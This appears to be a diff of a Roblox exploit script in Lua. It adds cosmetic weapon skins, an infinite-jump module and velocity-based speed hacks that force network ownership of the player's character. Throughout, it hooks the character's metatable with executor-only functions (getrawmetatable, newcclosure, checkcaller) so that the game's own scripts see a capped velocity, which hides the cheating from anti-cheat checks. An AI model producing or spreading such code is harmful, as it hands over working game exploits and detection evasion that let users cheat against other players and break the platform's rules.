+        if not part or not handle or not part:IsA("BasePart") or not handle:IsA("BasePart") then return end
+        setPartSafe(part)
+        local w = Instance.new("WeldConstraint")
+        w.Name   = "FlowerSkin_AssetWeld"
+        w.Part0  = handle
+        w.Part1  = part
+        w.Parent = part
+    end
+
+    local function rememberOriginal(tool)
+        if not tool then return end
+        local handle = tool:FindFirstChild("Handle")
+        local slash  = tool:FindFirstChild("Slash")
+        State.Original[tool] = State.Original[tool] or {}
+        local o = State.Original[tool]
+        if handle and handle:IsA("BasePart") and not o.Handle then
+            o.Handle = {
+                Transparency = handle.Transparency,
+                LocalTransparencyModifier = handle.LocalTransparencyModifier,
+                CastShadow = handle.CastShadow,
+            }
+        end
+        if slash and slash:IsA("Sound") and not o.SlashSoundId then
+            o.SlashSoundId = slash.SoundId
+        end
+    end
+
+    local function captureKatanaTemplate()
+        if State.OriginalKatanaTemplate then return end
+        local function scan(container)
+            if not container then return end
+            local bat = container:FindFirstChild("Bat")
+            if not bat then return end
+            local folder = bat:FindFirstChild("FlowerSkin_KatanaRealistic")
+            local asset  = folder and folder:FindFirstChild("FlowerSkin_AssetKatana")
+            if asset then State.OriginalKatanaTemplate = asset:Clone() end
+        end
+        scan(LocalPlayer:FindFirstChildOfClass("Backpack"))
+        scan(LocalPlayer.Character)
+    end
+
+    local function hideOriginalHandle(tool, hidden)
+        local handle = tool and tool:FindFirstChild("Handle")
+        if not handle or not handle:IsA("BasePart") then return end
+        rememberOriginal(tool)
+        if hidden then
+            handle.LocalTransparencyModifier = 1
+            handle.Transparency = 1
+            handle.CastShadow = false
+        else
+            local o = State.Original[tool] and State.Original[tool].Handle
+            handle.LocalTransparencyModifier = o and o.LocalTransparencyModifier or 0
+            handle.Transparency = o and o.Transparency or 0
+            handle.CastShadow = o and o.CastShadow
+            if handle.CastShadow == nil then handle.CastShadow = true end
+        end
+    end
+
+    local function setSlashSound(tool, soundId)
+        rememberOriginal(tool)
+        local slash = tool and tool:FindFirstChild("Slash")
+        if slash and slash:IsA("Sound") then
+            slash.SoundId = soundId or ((State.Original[tool] and State.Original[tool].SlashSoundId) or slash.SoundId)
+        end
+    end
+
+    local function removeSkin(tool)
+        if not tool then return end
+        local oldFolder = tool:FindFirstChild("FlowerSkin_KatanaRealistic")
+        if oldFolder then oldFolder:Destroy() end
+        local oldLoose = tool:FindFirstChild("FlowerSkin_AssetKatana")
+        if oldLoose then oldLoose:Destroy() end
+        hideOriginalHandle(tool, false)
+        setSlashSound(tool, nil)
+    end
+
+    local function addRedVFX(parentPart)
+        if not parentPart or not parentPart:IsA("BasePart") then return end
+        local existing = parentPart:FindFirstChild("FlowerSkin_ExtraRedVFX")
+        if existing then existing:Destroy() end
+
+        local top = Instance.new("Attachment")
+        top.Name = "FlowerSkin_ExtraRedVFX"
+        top.Position = Vector3.new(0, parentPart.Size.Y * 0.5, 0)
+        top.Parent = parentPart
+
+        local bottom = Instance.new("Attachment")
+        bottom.Name = "FlowerSkin_ExtraRedVFX_End"
+        bottom.Position = Vector3.new(0, -parentPart.Size.Y * 0.5, 0)
+        bottom.Parent = parentPart
+
+        local trail = Instance.new("Trail")
+        trail.Name = "FlowerSkin_ExtraRedVFX"
+        trail.Attachment0 = top
+        trail.Attachment1 = bottom
+        trail.Color = ColorSequence.new({
+            ColorSequenceKeypoint.new(0, KC.red2),
+            ColorSequenceKeypoint.new(1, Color3.new(0.54902, 0, 0)),
+        })
+        trail.Transparency = NumberSequence.new({
+            NumberSequenceKeypoint.new(0, 0.35),
+            NumberSequenceKeypoint.new(1, 1),
+        })
+        trail.Lifetime = 0.18
+        trail.LightEmission = 0.55
+        trail.Parent = parentPart
+
+        local emitter = Instance.new("ParticleEmitter")
+        emitter.Name = "FlowerSkin_ExtraRedVFX"
+        emitter.Color = ColorSequence.new({
+            ColorSequenceKeypoint.new(0, Color3.new(0.784314, 0, 0)),
+            ColorSequenceKeypoint.new(1, KC.red2),
+        })
+        emitter.LightEmission = 0.55
+        emitter.Rate = 14
+        emitter.Lifetime = NumberRange.new(0.25, 0.45)
+        emitter.Speed = NumberRange.new(0.2, 0.7)
+        emitter.SpreadAngle = Vector2.new(12, 12)
+        emitter.Size = NumberSequence.new({
+            NumberSequenceKeypoint.new(0, 0.08),
+            NumberSequenceKeypoint.new(1, 0),
+        })
+        emitter.Texture = "rbxasset://textures/particles/sparkles_main.dds"
+        emitter.Parent = parentPart
+    end
+
+    local function newPart(parent, name, size, offset, color, material)
+        local p = Instance.new("Part")
+        p.Name = name
+        p.Size = size
+        p.Color = color
+        p.Material = material or Enum.Material.Neon
+        p.TopSurface = Enum.SurfaceType.Smooth
+        p.BottomSurface = Enum.SurfaceType.Smooth
+        setPartSafe(p)
+        p.Parent = parent
+        return p, offset or CFrame.identity
+    end
+
+    local EXACT_TEMPLATE_NAMES = {
+        KATANA = { "FlowerSkin_AssetKatana", "Katana", "FlowerSkin_KatanaRealistic" },
+    }
+
+    local function isScriptObject(inst)
+        return inst:IsA("Script") or inst:IsA("LocalScript") or inst:IsA("ModuleScript")
+    end
+
+    local function stripScripts(root)
+        if not root then return end
+        if isScriptObject(root) then root:Destroy(); return end
+        for _, inst in ipairs(root:GetDescendants()) do
+            if isScriptObject(inst) then inst:Destroy() end
+        end
+    end
+
+    local function hasAnyBasePart(root)
+        if not root then return false end
+        if root:IsA("BasePart") then return true end
+        return root:FindFirstChildWhichIsA("BasePart", true) ~= nil
+    end
+
+    local function isGeneratedProxy(root)
+        local ok, v = pcall(function() return root:GetAttribute("CursedBatSkinsGenerated") end)
+        return ok and v == true
+    end
+
+    local function usableTemplate(root)
+        if not root or isGeneratedProxy(root) then return nil end
+        if root:IsA("Model") or root:IsA("Tool") or root:IsA("Folder") or root:IsA("BasePart") then
+            if hasAnyBasePart(root) then return root end
+        end
+        return nil
+    end
+
+    local function findUsableNamed(root, names)
+        if not root then return nil end
+        for _, name in ipairs(names) do
+            if root.Name == name then
+                local d = usableTemplate(root)
+                if d then return d end
+            end
+        end
+        for _, name in ipairs(names) do
+            local found = root:FindFirstChild(name, true)
+            local u = usableTemplate(found)
+            if u then return u end
+        end
+        return nil
+    end
+
+    local function assetTextFromId(assetId)
+        local raw = tostring(assetId or ""):gsub("%s+", "")
+        if raw == "" then return nil end
+        if raw:match("^rbxassetid://") or raw:match("^rbxasset://") then return raw end
+        if raw:match("^%d+$") then return "rbxassetid://" .. raw end
+        return raw
+    end
+
+    local function loadExactTemplateFromAssetId(skinName)
+        local assetText = assetTextFromId(State.ExactAssetIds[skinName])
+        if not assetText then return nil end
+        local loaded = {}
+        pcall(function() loaded = game:GetObjects(assetText) end)
+        if #loaded == 0 then
+            local id = tostring(assetText):match("(%d+)")
+            if id then
+                pcall(function()
+                    table.insert(loaded, InsertService:LoadAsset(tonumber(id)))
+                end)
+            end
+        end
+        local names = EXACT_TEMPLATE_NAMES[skinName] or {}
+        for _, root in ipairs(loaded) do
+            local exact = findUsableNamed(root, names) or usableTemplate(root)
+            if exact then
+                local clone = exact:Clone()
+                stripScripts(clone)
+                return clone
+            end
+        end
+        return nil
+    end
+
+    local function findExactTemplateInGame(skinName)
+        local names = EXACT_TEMPLATE_NAMES[skinName]
+        if not names then return nil end
+        local containers = {
+            LocalPlayer.Character,
+            LocalPlayer:FindFirstChildOfClass("Backpack"),
+            ReplicatedStorage2,
+            Lighting2,
+            workspace,
+        }
+        for _, container in ipairs(containers) do
+            local source = findUsableNamed(container, names)
+            if source then
+                local clone = source:Clone()
+                stripScripts(clone)
+                return clone
+            end
+        end
+        return nil
+    end
+
+    local function getExactTemplate(skinName)
+        if skinName == "KATANA" and State.OriginalKatanaTemplate then
+            return State.OriginalKatanaTemplate
+        end
+        if State.ExactTemplates[skinName] then return State.ExactTemplates[skinName] end
+        if State.ExactTemplateSearched[skinName] then return nil end
+        State.ExactTemplateSearched[skinName] = true
+        local loaded = loadExactTemplateFromAssetId(skinName) or findExactTemplateInGame(skinName)
+        if loaded then State.ExactTemplates[skinName] = loaded end
+        return loaded
+    end
+
+    local function containerToModel(clone, folder)
+        if clone:IsA("Model") then
+            clone.Name = "FlowerSkin_AssetKatana"
+            clone.Parent = folder
+            return clone
+        end
+        if clone:IsA("BasePart") then
+            local model = Instance.new("Model")
+            model.Name = "FlowerSkin_AssetKatana"
+            model.Parent = folder
+            clone.Parent = model
+            return model
+        end
+        if clone:IsA("Tool") or clone:IsA("Folder") then
+            local nested = clone:FindFirstChild("FlowerSkin_AssetKatana")
+                or clone:FindFirstChildWhichIsA("Model")
+                or clone:FindFirstChildWhichIsA("BasePart")
+            if nested and nested.Parent == clone then
+                nested.Parent = nil
+                clone:Destroy()
+                return containerToModel(nested, folder)
+            end
+            local model = Instance.new("Model")
+            model.Name = "FlowerSkin_AssetKatana"
+            model.Parent = folder
+            for _, child in ipairs(clone:GetChildren()) do
+                if not isScriptObject(child) then child.Parent = model end
+            end
+            clone:Destroy()
+            return model
+        end
+        return nil
+    end
+
+    local function applyExactMesh(tool, skinName)
+        local handle = tool and tool:FindFirstChild("Handle")
+        if not handle or not handle:IsA("BasePart") then return false end
+        local template = getExactTemplate(skinName)
+        if not template then return false end
+
+        local folder = Instance.new("Folder")
+        folder.Name = "FlowerSkin_KatanaRealistic"
+        folder.Parent = tool
+
+        local model = containerToModel(template:Clone(), folder)
+        if not model or not hasAnyBasePart(model) then
+            folder:Destroy()
+            return false
+        end
+        stripScripts(model)
+        pcall(function() model:SetAttribute("CursedBatSkinsExactMesh", true) end)
+
+        local firstPart
+        for _, inst in ipairs(model:GetDescendants()) do
+            if inst:IsA("BasePart") then
+                firstPart = firstPart or inst
+                setPartSafe(inst)
+            end
+        end
+        if not firstPart then folder:Destroy(); return false end
+
+        if model:IsA("Model") then
+            model.PrimaryPart = model.PrimaryPart or firstPart
+            pcall(function() model:PivotTo(handle.CFrame) end)
+        end
+        for _, inst in ipairs(model:GetDescendants()) do
+            if inst:IsA("BasePart") then weldToHandle(inst, handle) end
+        end
+
+        local vfxPart = model:FindFirstChild("SharpParts", true)
+            or model:FindFirstChild("WeaponPart", true)
+            or model:FindFirstChild("Handle", true)
+            or firstPart
+        if vfxPart and not vfxPart:FindFirstChild("FlowerSkin_ExtraRedVFX") then
+            addRedVFX(vfxPart)
+        end
+        return true
+    end
+
+    local function buildProxyModel(tool, skinName)
+        local handle = tool and tool:FindFirstChild("Handle")
+        if not handle or not handle:IsA("BasePart") then return nil end
+
+        local folder = Instance.new("Folder")
+        folder.Name = "FlowerSkin_KatanaRealistic"
+        folder.Parent = tool
+
+        local model = Instance.new("Model")
+        model.Name = "FlowerSkin_AssetKatana"
+        model:SetAttribute("CursedBatSkinsGenerated", true)
+        model.Parent = folder
+
+        local parts = {}
+        local function add(name, size, offset, color, material)
+            local part, cfOffset = newPart(model, name, size, offset, color, material)
+            part.CFrame = handle.CFrame * cfOffset
+            weldToHandle(part, handle)
+            table.insert(parts, part)
+            return part
+        end
+
+        if skinName == "KATANA" then
+            add("Handle2", Vector3.new(0.22, 1.0, 0.22), CFrame.new(0, -0.85, 0), Color3.new(0.04, 0.04, 0.045), Enum.Material.Metal)
+            local sharp = add("SharpParts", Vector3.new(0.22, 3.35, 0.12), CFrame.new(0, 1.05, 0), KC.red2, Enum.Material.Neon)
+            add("WeaponPart", Vector3.new(0.3, 2.7, 0.08), CFrame.new(0.08, 1.15, 0), KC.red, Enum.Material.Neon)
+            add("NeonAccent", Vector3.new(0.75, 0.12, 0.42), CFrame.new(0, -0.28, 0), KC.gold, Enum.Material.Neon)
+            addRedVFX(sharp)
+        end
+        model.PrimaryPart = parts[1]
+        return model
+    end
+
+    local SKIN_SOUND_IDS = {
+        KATANA = "rbxassetid://111808555599832",
+    }
+
+    local function applySkin(skinName)
+        captureKatanaTemplate()
+        local tool = findBatForKatanaSkin()
+        if not tool then
+            State.LastBat = nil
+            State.LastAppliedSkin = nil
+            return false
+        end
+        rememberOriginal(tool)
+        removeSkin(tool)
+        if skinName == "NONE" then
+            State.LastBat = tool
+            State.LastAppliedSkin = skinName
+            return true
+        end
+        hideOriginalHandle(tool, true)
+        setSlashSound(tool, SKIN_SOUND_IDS[skinName])
+        if not applyExactMesh(tool, skinName) then
+            buildProxyModel(tool, skinName)
+        end
+        local handle = tool:FindFirstChild("Handle")
+        if handle then
+            local fire = handle:FindFirstChildOfClass("Fire") or handle:FindFirstChild("Fire")
+            if fire and fire:IsA("Fire") then
+                fire.Enabled = true
+                fire.Color = KC.red
+                fire.SecondaryColor = KC.red2
+            end
+        end
+        State.LastBat = tool
+        State.LastAppliedSkin = skinName
+        return true
+    end
+
+    return {
+        State = State,
+        ApplySkin = applySkin,
+        SetExactAssetId = function(assetId)
+            State.ExactAssetIds.KATANA = tostring(assetId or "")
+            State.ExactTemplateSearched.KATANA = nil
+            State.ExactTemplates.KATANA = nil
+        end,
+    }
+end)()
+
+_G.CursedBatKatana = KatanaSkin
+
+task.spawn(function()
+    while true do
+        if katanaSkinEnabled then
+            local bat
+            local c = LP.Character
+            if c then
+                local t = c:FindFirstChild("Bat")
+                if t and t:IsA("Tool") then bat = t end
+            end
+            if not bat then
+                local bp = LP:FindFirstChildOfClass("Backpack")
+                if bp then
+                    local t = bp:FindFirstChild("Bat")
+                    if t and t:IsA("Tool") then bat = t end
+                end
+            end
+            if bat and (bat ~= KatanaSkin.State.LastBat or KatanaSkin.State.LastAppliedSkin ~= "KATANA") then
+                pcall(function() KatanaSkin.ApplySkin("KATANA") end)
+            end
+        end
+        task.wait(0.5)
+    end
 end)
-VelHook.state={hooked=false,roots=setmetatable({},{__mode="k"})}
-VelHook.isSuspended=function()
-	return State.batAimbotToggled==true or State.batBypassEnabled==true or State.dropEnabled==true
-		or State.autoLeftEnabled==true or State.autoRightEnabled==true
-		or next(VelHook.flags)~=nil
+
+minecraftBatSkinEnabled = false
+minecraftBatSkinColorMode = "Default"
+MinecraftBatSetVisual = nil
+MinecraftBatColorSelector = nil
+
+local MinecraftBatSkin = (function()
+    local MB_ASSET_ID = "rbxassetid://18566246244"
+    local MB_POS_OFFSET = _CFnew(-0.02, -0.52, -0.2)
+    local MB_ROT_OFFSET = CFrame.Angles(math.rad(45), math.rad(0), math.rad(5))
+    local MB_SCALE = 2
+
+    local MB_COLORS = {
+        ["Default"]       = nil,
+        ["Abyss Blue"]    = Color3.fromRGB(0, 40, 150),
+        ["Venom Green"]   = Color3.fromRGB(20, 255, 50),
+        ["Royal Gold"]    = Color3.fromRGB(255, 200, 0),
+        ["Velvet Rose"]   = Color3.fromRGB(220, 20, 100),
+        ["Crimson Night"] = Color3.fromRGB(90, 0, 20),
+    }
+
+    local State = {
+        enabled = false,
+        colorMode = "Default",
+        cachedVisualPart = nil,
+        rgbConnection = nil,
+    }
+
+    local okLoad, objects = pcall(function() return game:GetObjects(MB_ASSET_ID) end)
+    if okLoad and objects and #objects > 0 then
+        local model = objects[1]
+        State.cachedVisualPart = model:IsA("BasePart") and model
+            or model:FindFirstChildWhichIsA("BasePart", true)
+    end
+
+    local function mbSetColor(visual, color)
+        if not visual or not color then return end
+        visual.Color = color
+        if visual:IsA("UnionOperation") then
+            pcall(function() visual.UsePartColor = true end)
+        end
+        local sm = visual:FindFirstChildWhichIsA("SpecialMesh")
+        if sm then
+            sm.VertexColor = Vector3.new(color.R, color.G, color.B)
+        end
+    end
+
+    local function mbFindBat()
+        local char = LP.Character
+        if char then
+            local t = char:FindFirstChild("Bat")
+            if t and t:IsA("Tool") then return t end
+        end
+        local bp = LP:FindFirstChildOfClass("Backpack")
+        if bp then
+            local t = bp:FindFirstChild("Bat")
+            if t and t:IsA("Tool") then return t end
+        end
+        return nil
+    end
+
+    local function mbRemoveVisual(tool)
+        if not tool then return end
+        local old = tool:FindFirstChild("CustomUnionVisual")
+        if old then pcall(function() old:Destroy() end) end
+        local handle = tool:FindFirstChild("Handle")
+        if handle then
+            handle.Transparency = 0
+            for _, child in ipairs(handle:GetChildren()) do
+                if child:IsA("SpecialMesh") or child:IsA("Mesh") or child:IsA("Decal") then
+                    pcall(function() child.Transparency = 0 end)
+                end
+            end
+        end
+    end
+
+    local function mbApplyVisual(tool)
+        if not tool or tool.Name ~= "Bat" or not State.cachedVisualPart then return end
+        local handle = tool:WaitForChild("Handle", 2)
+        if not handle then return end
+
+        local oldVisual = tool:FindFirstChild("CustomUnionVisual")
+        if oldVisual then oldVisual:Destroy() end
+
+        handle.Transparency = 1
+        for _, child in ipairs(handle:GetChildren()) do
+            if child:IsA("SpecialMesh") or child:IsA("Mesh") or child:IsA("Decal") then
+                pcall(function() child.Transparency = 1 end)
+            end
+        end
+
+        local newVisual = State.cachedVisualPart:Clone()
+        newVisual.Name = "CustomUnionVisual"
+        newVisual.CanCollide = false
+        newVisual.Massless = true
+        newVisual.Anchored = false
+
+        local tempModel = Instance.new("Model")
+        newVisual.Parent = tempModel
+        tempModel.PrimaryPart = newVisual
+        pcall(function() tempModel:ScaleTo(MB_SCALE) end)
+        newVisual.Parent = nil
+        tempModel:Destroy()
+
+        if State.colorMode == "RGB" then
+            mbSetColor(newVisual, Color3.fromHSV(tick() % 3 / 3, 1, 1))
+        elseif MB_COLORS[State.colorMode] then
+            mbSetColor(newVisual, MB_COLORS[State.colorMode])
+        end
+
+        for _, child in ipairs(newVisual:GetChildren()) do
+            if child:IsA("Weld") or child:IsA("WeldConstraint") then child:Destroy() end
+        end
+
+        newVisual.CFrame = handle.CFrame * MB_POS_OFFSET * MB_ROT_OFFSET
+        newVisual.Parent = tool
+
+        local weld = Instance.new("WeldConstraint")
+        weld.Part0 = handle
+        weld.Part1 = newVisual
+        weld.Parent = newVisual
+    end
+
+    local function mbStartRGB()
+        if State.rgbConnection then return end
+        State.rgbConnection = RunService.RenderStepped:Connect(function()
+            if not State.enabled or State.colorMode ~= "RGB" then return end
+            local tool = mbFindBat()
+            if not tool then return end
+            local visual = tool:FindFirstChild("CustomUnionVisual")
+            if visual then
+                mbSetColor(visual, Color3.fromHSV(tick() % 3 / 3, 1, 1))
+            end
+        end)
+    end
+
+    local function mbStopRGB()
+        if State.rgbConnection then
+            State.rgbConnection:Disconnect()
+            State.rgbConnection = nil
+        end
+    end
+
+    return {
+        State   = State,
+        Colors  = MB_COLORS,
+        FindBat = mbFindBat,
+        Apply   = function()
+            if not State.enabled then return end
+            local tool = mbFindBat()
+            if tool then mbApplyVisual(tool) end
+            if State.colorMode == "RGB" then mbStartRGB() end
+        end,
+        Remove  = function()
+            mbStopRGB()
+            local char = LP.Character
+            if char then
+                local t = char:FindFirstChild("Bat")
+                if t then mbRemoveVisual(t) end
+            end
+            local bp = LP:FindFirstChildOfClass("Backpack")
+            if bp then
+                local t = bp:FindFirstChild("Bat")
+                if t then mbRemoveVisual(t) end
+            end
+        end,
+        SetColorMode = function(mode)
+            State.colorMode = mode
+            if not State.enabled then return end
+            if mode == "RGB" then mbStartRGB() else mbStopRGB() end
+            local tool = mbFindBat()
+            if tool then mbApplyVisual(tool) end
+        end,
+    }
+end)()
+
+task.spawn(function()
+    while true do
+        if minecraftBatSkinEnabled then
+            MinecraftBatSkin.State.enabled = true
+            local tool = MinecraftBatSkin.FindBat()
+            if tool and not tool:FindFirstChild("CustomUnionVisual") then
+                pcall(MinecraftBatSkin.Apply)
+            end
+        else
+            MinecraftBatSkin.State.enabled = false
+        end
+        task.wait(0.5)
+    end
+end)
+
+_G.AmbitiousNormalInfJump = _G.AmbitiousNormalInfJump or {
+    holdPressed = false, holdActive = false,
+    controllerActive = false, mobilePressed = false,
+    mobileActive = false, hooked = {}
+}
+
+function _G._jumpEnsureProxy()
+    local char = LP.Character
+    if not char then return nil end
+    return char:FindFirstChild("HumanoidRootPart")
 end
-VelHook.hook=function(character)
-	local hook=VelHook.state
-	hook.roots=setmetatable({},{__mode="k"})
-	if not character then
-		return nil
-	end
-	local root=character:WaitForChild("HumanoidRootPart",5)
-	if not root then
-		return nil
-	end
-	hook.roots[root]=true
-	if hook.hooked then
-		return root
-	end
-	if type(getrawmetatable)~="function"or type(setreadonly)~="function"
-		or type(newcclosure)~="function"or type(checkcaller)~="function"then
-		return root
-	end
-	pcall(function()
-		local metatable=getrawmetatable(root)
-		if not metatable then
-			return
-		end
-		local oldIndex=rawget(metatable,"__index")
-		if type(oldIndex)~="function"and type(oldIndex)~="table"then
-			return
-		end
-		local function original(object,key)
-			if type(oldIndex)=="function"then
-				return oldIndex(object,key)
-			end
-			return oldIndex[key]
-		end
-		setreadonly(metatable,false)
-		metatable.__index=newcclosure(function(object,key)
-			if not checkcaller()and hook.roots[object]
-				and(key=="AssemblyLinearVelocity"or key=="Velocity")
-				and not VelHook.isSuspended()then
-				local real=original(object,key)
-				if real and real.Magnitude>20 then
-					return real.Unit*20
-				end
-				return real
-			end
-			return original(object,key)
-		end)
-		setreadonly(metatable,true)
-		hook.hooked=true
-	end)
-	return root
+
+function _G.AmbitiousApplyNormalInfJumpBoost(boost)
+    if not infJumpEnabled then return end
+    local char = LP.Character
+    if not char then return end
+    local hum = char:FindFirstChildOfClass("Humanoid")
+    if not hum or hum.Health <= 0 then return end
+    local proxy = _G._jumpEnsureProxy()
+    if not proxy then return end
+    local curVel = proxy.Velocity
+    proxy.Velocity = _V3new(curVel.X, boost or 50, curVel.Z)
 end
-VelHook.read=function(root)
-	local roots=VelHook.state.roots
-	local wasHooked=roots[root]
-	if wasHooked then
-		roots[root]=nil
-	end
-	local velocity=root.AssemblyLinearVelocity
-	if wasHooked then
-		roots[root]=wasHooked
-	end
-	return velocity
+
+function _G.AmbitiousStopNormalInfJumpHoldState()
+    local S = _G.AmbitiousNormalInfJump
+    S.holdPressed = false
+    S.holdActive = false
+    S.controllerActive = false
+    S.mobilePressed = false
+    S.mobileActive = false
 end
-LP.CharacterAdded:Connect(setupChar)
+
+UIS.JumpRequest:Connect(function()
+    _G.AmbitiousApplyNormalInfJumpBoost(50)
+end)
+
+UIS.InputBegan:Connect(function(input)
+    if UIS:GetFocusedTextBox() then return end
+    local S = _G.AmbitiousNormalInfJump
+
+    if input.UserInputType == Enum.UserInputType.Keyboard
+       and input.KeyCode == Enum.KeyCode.Space then
+        if infJumpMode == "MANUAL" then return end
+        S.holdPressed = true
+        task.delay(0.12, function()
+            if _G.AmbitiousNormalInfJump.holdPressed and infJumpEnabled then
+                _G.AmbitiousNormalInfJump.holdActive = true
+                _G.AmbitiousApplyNormalInfJumpBoost(50)
+            end
+        end)
+    elseif input.KeyCode == Enum.KeyCode.ButtonA
+       and input.UserInputType.Name:match("^Gamepad") then
+        if infJumpMode ~= "MANUAL" then S.controllerActive = true end
+    end
+end)
+
+UIS.InputEnded:Connect(function(input)
+    local S = _G.AmbitiousNormalInfJump
+    if input.UserInputType == Enum.UserInputType.Keyboard
+       and input.KeyCode == Enum.KeyCode.Space then
+        S.holdPressed = false
+        S.holdActive  = false
+    end
+    if input.KeyCode == Enum.KeyCode.ButtonA
+       and input.UserInputType.Name:match("^Gamepad") then
+        S.controllerActive = false
+    end
+end)
+
+function _G.AmbitiousHookNormalInfMobileJumpButton(obj)
+    local S = _G.AmbitiousNormalInfJump
+    if not obj or obj.Name ~= "JumpButton"
+       or not obj:IsA("GuiButton") or S.hooked[obj] then return end
+    S.hooked[obj] = true
+    obj.InputBegan:Connect(function(input)
+        if input.UserInputType ~= Enum.UserInputType.Touch
+           or not infJumpEnabled then return end
+        if infJumpMode == "MANUAL" then return end
+        S.mobilePressed = true
+        task.delay(0.12, function()
+            if S.mobilePressed and infJumpEnabled then
+                S.mobileActive = true
+                _G.AmbitiousApplyNormalInfJumpBoost(50)
+            end
+        end)
+    end)
+    obj.InputEnded:Connect(function(input)
+        if input.UserInputType == Enum.UserInputType.Touch then
+            S.mobilePressed = false
+            S.mobileActive  = false
+        end
+    end)
+end
+
+do
+    local pg = LP:FindFirstChildOfClass("PlayerGui")
+    if pg then
+        for _, obj in ipairs(pg:GetDescendants()) do
+            _G.AmbitiousHookNormalInfMobileJumpButton(obj)
+        end
+        pg.DescendantAdded:Connect(function(obj)
+            task.defer(_G.AmbitiousHookNormalInfMobileJumpButton, obj)
+        end)
+    end
+end
+
+RunService.Heartbeat:Connect(function()
+    local S = _G.AmbitiousNormalInfJump
+    if infJumpEnabled and infJumpMode == "HOLD"
+       and (S.holdActive or S.mobileActive or S.controllerActive) then
+        _G.AmbitiousApplyNormalInfJumpBoost(50)
+    end
+end)
+
+function _G.setInfJumpInternal(on)
+    infJumpEnabled = on and true or false
+    if not infJumpEnabled then
+        _G.AmbitiousStopNormalInfJumpHoldState()
+        local ch = LP.Character
+        local hrp = ch and ch:FindFirstChild("HumanoidRootPart")
+        if hrp then pcall(function() hrp.Velocity = _V3zero end) end
+    end
+end
+
+InfiniteJump = {
+    start = function() _G.setInfJumpInternal(true)  end,
+    stop  = function() _G.setInfJumpInternal(false) end,
+    isRunning = function() return infJumpEnabled == true end,
+    setJumpPower = function() end,
+}
+
+local function getCharParts()
+    local char = LP.Character
+    if not char then return nil, nil end
+    local hum = char:FindFirstChildOfClass("Humanoid")
+    local root = char:FindFirstChild("HumanoidRootPart")
+    if not hum or not root then return nil, nil end
+    return hum, root
+end
+
+local function claimOwnership(root)
+    pcall(function() root:SetNetworkOwner(LP) end)
+end
+
+function getActiveMoveSpeed()
+    if laggerCarryToggled then return LAGGER_CARRY_SPEED
+    elseif laggerToggled then return LAGGER_SPEED
+    elseif speedMode then return CS
+    else return NS end
+end
+
+local _velChecked = {}
+local _hookedVelParts = {}
+
+local function _setupVelChecked(char)
+    _velChecked = {}
+    if not char then return end
+    local hrp = char:WaitForChild("HumanoidRootPart", 5)
+    if hrp then _velChecked[hrp] = true end
+    return hrp
+end
+
+local _hookVelSupported = nil
+local function _hookVelHRP(hrp)
+    if not hrp or _hookedVelParts[hrp] then return end
+    if _hookVelSupported == false then return end
+    if _hookVelSupported == nil then
+        _hookVelSupported = (type(getrawmetatable) == "function")
+            and (type(setreadonly) == "function")
+            and (type(newcclosure) == "function")
+            and (type(checkcaller) == "function")
+    end
+    if not _hookVelSupported then return end
+    _hookedVelParts[hrp] = true
+    local ok = pcall(function()
+        local mt = getrawmetatable(hrp)
+        if not mt then return end
+        setreadonly(mt, false)
+        local originalVelIndex = rawget(mt, "__index")
+        mt.__index = newcclosure(function(self, key)
+            if not checkcaller() and _velChecked[self]
+               and (key == "AssemblyLinearVelocity" or key == "Velocity") then
+                local real
+                if type(originalVelIndex) == "function" then
+                    real = originalVelIndex(self, key)
+                elseif type(originalVelIndex) == "table" then
+                    real = originalVelIndex[key]
+                end
+                if real and real.Magnitude > 20 then return real.Unit * 20 end
+                return real
+            end
+            if type(originalVelIndex) == "function" then
+                return originalVelIndex(self, key)
+            elseif type(originalVelIndex) == "table" then
+                return originalVelIndex[key]
+            end
+        end)
+        setreadonly(mt, true)
+    end)
+    if not ok then _hookVelSupported = false end
+end
+
 if LP.Character then
-	task.spawn(function()
-		setupChar(LP.Character)
-	end)
+    local _hrp0 = _setupVelChecked(LP.Character)
+    _hookVelHRP(_hrp0)
 end
+
+local function _isRagdollState(hum)
+    if not hum then return true end
+    local st = hum:GetState()
+    return hum.PlatformStand
+        or st == Enum.HumanoidStateType.Physics
+        or st == Enum.HumanoidStateType.Ragdoll
+        or st == Enum.HumanoidStateType.FallingDown
+end
+
+local function _applyVelocitySpeed(dir, speed, hrp)
+    if not hrp or not hrp.Parent then return end
+    if autoBatV2Enabled or batDesyncTpEnabled or autoBatEnabled then return end
+    if dir and dir.Magnitude > 0.05 then
+        pcall(function()
+            if hrp.SetNetworkOwner then hrp:SetNetworkOwner(LP) end
+        end)
+        local unit = dir.Unit
+        local vy = hrp.AssemblyLinearVelocity.Y
+        hrp.AssemblyLinearVelocity = _V3new(unit.X * speed, vy, unit.Z * speed)
+    else
+        local vy = hrp.AssemblyLinearVelocity.Y
+        hrp.AssemblyLinearVelocity = _V3new(0, vy, 0)
+    end
+end
+
+function getAutoPathSpeed()
+    if laggerCarryToggled or laggerToggled then return LAGGER_SPEED end
+    return NS
+end
+
+ANIM_PACKS = {
+    ["Zombie"] = { idle1="rbxassetid://616158929", idle2="rbxassetid://616160636", walk="rbxassetid://616168032", run="rbxassetid://616163682", jump="rbxassetid://616161997", fall="rbxassetid://616157476", climb="rbxassetid://616156119", swim="rbxassetid://616165109", swimidle="rbxassetid://616166655" },
+    ["Ninja"] = { idle1="rbxassetid://656117400", idle2="rbxassetid://656117400", walk="rbxassetid://656121766", run="rbxassetid://656118852", jump="rbxassetid://656117878", fall="rbxassetid://656115606", climb="rbxassetid://656114359", swim="rbxassetid://656117400", swimidle="rbxassetid://656117400" },
+    ["Knight"] = { idle1="rbxassetid://657595757", idle2="rbxassetid://657595757", walk="rbxassetid://657552124", run="rbxassetid://657564596", jump="rbxassetid://658409194", fall="rbxassetid://657600338", climb="rbxassetid://658360781", swim="rbxassetid://657595757", swimidle="rbxassetid://657595757" },
+    ["Elder"] = { idle1="rbxassetid://845397899", idle2="rbxassetid://845397899", walk="rbxassetid://845403856", run="rbxassetid://845386501", jump="rbxassetid://845398858", fall="rbxassetid://845397673", climb="rbxassetid://845392038", swim="rbxassetid://845397899", swimidle="rbxassetid://845397899" },
+    ["Levitate"] = { idle1="rbxassetid://616006778", idle2="rbxassetid://616006778", walk="rbxassetid://616013216", run="rbxassetid://616013216", jump="rbxassetid://616008936", fall="rbxassetid://616005863", climb="rbxassetid://616003713", swim="rbxassetid://616006778", swimidle="rbxassetid://616006778" },
